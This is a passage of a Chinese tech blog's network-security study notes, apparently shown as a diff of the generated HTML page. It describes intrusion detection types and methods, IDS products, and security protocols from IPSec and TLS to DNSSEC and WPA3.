+<p>部署再交换机镜像口、网关旁，抓全部流量，查看数据包、协议、攻击特征。</p>
+<p>典型场景：端口扫描、暴力破解、SQL注入、XSS、漏洞利用、异常连接。</p>
+<p>2、基于主机的入侵检测HIDS</p>
+<p>装在服务器&#x2F;PC本机，监控进程、文件、注册表、日志、系统调用。</p>
+<p>典型场景：文件被篡改、后门程序运行、异常提权、敏感文件访问、主机被植入木马。</p>
+<p><strong>三种检测原理</strong>：</p>
+<p>1、特征检测</p>
+<p>内置攻击特征库，匹配上就告警。</p>
+<p>优点：准确率高、误报少<br>缺点：认不出新攻击（零日攻击）</p>
+<p>2、异常检测</p>
+<p>先学习正常行为模型，偏离就告警。</p>
+<p>优点：能发现新型攻击<br>缺点：误报相对多</p>
+<p>3、协议分析检测</p>
+<p>深度解析协议（HTTP、DNS），发现协议机型、违规操作，常用于对抗缓冲区溢出、构造包攻击。</p>
+<p><strong>主流产品</strong></p>
+<p>商业：深信服、启明星辰等</p>
+<p>开源：Snort（经典IDS），Suricata（高性能多线程）、OSSEC（主机HIDS）、Wazuh（云原生HIDS）。</p>
+<h3 id="网络安全协议"><a href="#网络安全协议" class="headerlink" title="网络安全协议"></a>网络安全协议</h3><h4 id="网络层"><a href="#网络层" class="headerlink" title="网络层"></a>网络层</h4><p><strong>IPSec</strong></p>
+<p>对整个IP包加密，有传输和隧道两种模式。如果内部包是IP包，在传输模式下，外部头决定保护内部IP包的IPSec策略；在隧道模式下，内部IP包决定保护其内容的IPSec策略。</p>
+<p>两个重要组件：</p>
+<p>AH：认证头，保证完整性、身份<br>ESP：封装安全载荷，提供加密</p>
+<h4 id="传输层"><a href="#传输层" class="headerlink" title="传输层"></a>传输层</h4><p><strong>1、TLS&#x2F;SSL</strong></p>
+<p>当前主流：TLS1.2&#x2F;1.3，SSL已不再安全，被TLS逐渐取代。</p>
+<p>作用：加密传输内容、验证服务器身份、防止窃听、篡改、中间人攻击。</p>
+<p>典型应用：HTTPS &#x3D; HTTP + TLS</p>
+<p><strong>2、SSH（Secure Shell）</strong></p>
+<p>远程登陆、文件传输加密。</p>
+<p>应用：服务器远程管理、SCP&#x2F;SFTP文件传输</p>
+<h4 id="应用层"><a href="#应用层" class="headerlink" title="应用层"></a>应用层</h4><p><strong>1、HTTPS</strong></p>
+<p>HTTP+TLS，加密网页浏览，保护账号、密码、支付信息，目前应用广泛。</p>
+<p><strong>2、SFTP&#x2F;SCP</strong></p>
+<p>基于SSH的安全文件传输，替代明文的FTP。</p>
+<p><strong>3、FTPS</strong></p>
+<p>FTP+TLS加密，也是安全文件传输，和SFTP不同的实现。</p>
+<p><strong>4、POP3S&#x2F;IMAPS&#x2F;SMTPS</strong></p>
+<p>邮件协议的加密版本，保护邮箱账号、邮件内容不被窃听。</p>
+<p><strong>5、DNSSEC</strong></p>
+<p>对DNS记录签名验证，防止DNS污染、域名劫持。</p>
+<h4 id="无线安全协议"><a href="#无线安全协议" class="headerlink" title="无线安全协议"></a>无线安全协议</h4><p><strong>WPA2</strong>&#x2F;<strong>WPA3</strong></p>
+<p>WIFI加密标准，WPA2-AES目前最普及，WPA3更安全，抗字典、抗嗅探。</p>
+<p><strong>WEP</strong></p>
+<p>老式无线加密，早已被破解，不安全。</p>
+
+      
+    </div>
+    <footer class="entry-meta entry-footer">
+      
+	<span class="ico-folder"></span>
+    <a class="article-category-link" href="/tech-posts/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">网络安全</a>
+
+      
+      
+    </footer>
+    <hr class="entry-footer-hr">
+  </div>
+  
+    
+<nav id="article-nav">
+  
+    <a href="/tech-posts/2026/1117/" id="article-nav-newer" class="article-nav-link-wrap">
+      <strong class="article-nav-caption">上一篇</strong>
+      <div class="article-nav-title">
+        
+          数据结构笔记
+        
+      </div>
+    </a>
+  
+  
+    <a href="/tech-posts/2026/0503/" id="article-nav-older" class="article-nav-link-wrap">
+      <strong class="article-nav-caption">下一篇</strong>
+      <div class="article-nav-title">计算机网络</div>
+    </a>
+  
+</nav>
+
+  
+</article>
+
+<!-- Table of Contents -->
+
+  <aside id="sidebar">
+    <div id="toc" class="toc-article">
+    <strong class="toc-title">文章目录</strong>
+    
+      <ol class="nav"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8%E6%9C%AF%E8%AF%AD"><span class="nav-number">1.</span> <span class="nav-text">网络安全术语</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#POC"><span class="nav-number">1.1.</span> <span class="nav-text">POC</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#EXP"><span class="nav-number">1.2.</span> <span class="nav-text">EXP</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#Payload"><span class="nav-number">1.3.</span> <span class="nav-text">Payload</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#Shellcode"><span class="nav-number">1.4.</span> <span class="nav-text">Shellcode</span></a></li></ol></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%B7%A5%E5%85%B7"><span class="nav-number">2.</span> <span class="nav-text">工具</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#NetCat"><span class="nav-number">2.1.</span> <span class="nav-text">NetCat</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#masscan"><span class="nav-number">2.2.</span> <span class="nav-text">masscan</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#Nmap"><span class="nav-number">2.3.</span> <span class="nav-text">Nmap</span></a></li></ol></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%AF%86%E7%A0%81%E5%AD%A6"><span class="nav-number">3.</span> <span class="nav-text">密码学</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#%E6%95%B0%E6%8D%AE%E5%8A%A0%E5%AF%86"><span class="nav-number">3.1.</span> <span class="nav-text">数据加密</span></a><ol class="nav-child"><li class="nav-item nav-level-5"><a class="nav-link" href="#%E5%AF%B9%E7%A7%B0%E5%8A%A0%E5%AF%86"><span class="nav-number">3.1.1.</span> <span class="nav-text">对称加密</span></a></li><li class="nav-item nav-level-5"><a class="nav-link" href="#%E9%9D%9E%E5%AF%B9%E7%A7%B0%E5%8A%A0%E5%AF%86"><span class="nav-number">3.1.2.</span> <span class="nav-text">非对称加密</span></a></li></ol></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E5%93%88%E5%B8%8C%E7%AE%97%E6%B3%95"><span class="nav-number">3.2.</span> <span class="nav-text">哈希算法</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E6%95%B0%E5%AD%97%E7%AD%BE%E5%90%8D"><span class="nav-number">3.3.</span> <span class="nav-text">数字签名</span></a></li></ol></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%85%A5%E4%BE%B5%E6%A3%80%E6%B5%8B%E6%8A%80%E6%9C%AF"><span class="nav-number">4.</span> <span class="nav-text">入侵检测技术</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8%E5%8D%8F%E8%AE%AE"><span class="nav-number">5.</span> <span class="nav-text">网络安全协议</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#%E7%BD%91%E7%BB%9C%E5%B1%82"><span class="nav-number">5.1.</span> <span class="nav-text">网络层</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E4%BC%A0%E8%BE%93%E5%B1%82"><span class="nav-number">5.2.</span> <span class="nav-text">传输层</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E5%BA%94%E7%94%A8%E5%B1%82"><span class="nav-number">5.3.</span> <span class="nav-text">应用层</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E6%97%A0%E7%BA%BF%E5%AE%89%E5%85%A8%E5%8D%8F%E8%AE%AE"><span class="nav-number">5.4.</span> <span class="nav-text">无线安全协议</span></a></li></ol></li></ol>
+    
+    </div>
+  </aside>
+</section>
+        
+      </div>
+
+    </div>
+    <!-- <nav id="mobile-nav">
+  
+    <a href="/tech-posts/" class="mobile-nav-link">Home</a>
+  
+    <a href="/tech-posts/archives" class="mobile-nav-link">Archives</a>
+  
+    <a href="/tech-posts/categories" class="mobile-nav-link">Categories</a>
+  
+</nav> -->
+    <footer id="footer" class="site-footer">
+  
+
+  <div class="clearfix container">
+      <div class="site-info">
+	      &copy; 2020-2026 技术文章 版权所有.
+        
+            <span id="busuanzi_container_site_uv">
+              访客量:<span id="busuanzi_value_site_uv"></span> 
+              访问量:<span id="busuanzi_value_site_pv"></span>
+            </span>
+          
+      </div>
+      <div class="site-credit">
+        Theme by <a href="https://github.com/iTimeTraveler/hexo-theme-hipaper" target="_blank">hipaper</a>
+      </div>
+  </div>
+</footer>
+
+
+<!-- min height -->
+
+<script>
+    var wrapdiv = document.getElementById("wrap");
+    var contentdiv = document.getElementById("content");
+
+    wrapdiv.style.minHeight = document.body.offsetHeight - document.getElementById("allheader").offsetHeight - document.getElementById("footer").offsetHeight + "px";
+    contentdiv.style.minHeight = document.body.offsetHeight - document.getElementById("allheader").offsetHeight - document.getElementById("footer").offsetHeight + "px";
+
+
+    <!-- headerblur min height -->
+    
+    
+</script>
+    
+<div style="display: none;">
+  <script src="https://s11.cnzz.com/z_stat.php?id=1260716016&web_id=1260716016" language="JavaScript"></script>
+</div>
+
+<!-- mathjax config similar to math.stackexchange -->
+
+<script type="text/x-mathjax-config">
+  MathJax.Hub.Config({
+    tex2jax: {
+      inlineMath: [ ['$','$'], ["\\(","\\)"] ],
+      processEscapes: true
+    }
+  });
+</script>
+
+<script type="text/x-mathjax-config">
+    MathJax.Hub.Config({
+      tex2jax: {
+        skipTags: ['script', 'noscript', 'style', 'textarea', 'pre', 'code']
+      }
+    });
+</script>
+
+<script type="text/x-mathjax-config">
+    MathJax.Hub.Queue(function() {
+        var all = MathJax.Hub.getAllJax(), i;
+        for(i=0; i < all.length; i += 1) {
+            all[i].SourceElement().parentNode.className += ' has-jax';
+        }
+    });
+</script>
+
+<script type="text/javascript" src="https://cdn.mathjax.org/mathjax/latest/MathJax.js?config=TeX-AMS-MML_HTMLorMML">
+</script>
+
+
+  
+<link rel="stylesheet" href="/tech-posts/fancybox/jquery.fancybox.css">
+
+  
+<script src="/tech-posts/fancybox/jquery.fancybox.pack.js"></script>
+
+
+
+
+<script src="/tech-posts/js/script.js"></script>
+
+
+<script src="/tech-posts/js/bootstrap.js"></script>
+
+
+<script src="/tech-posts/js/main.js"></script>
+
+
+
+
+
+
+
+
+
+	<!-- <script async src="//cdn.busuanzi.cc/busuanzi/3.6.9/busuanzi.mini.js"></script>-->
+	<script defer src="https://cn.vercount.one/js"></script>
+	</script>
+
+
+
+
+
+
+  </div>
+
+  <a id="rocket" href="#top" class=""></a>
+  <script type="text/javascript" src="/js/totop.js" async=""></script>
+</body>
+</html>
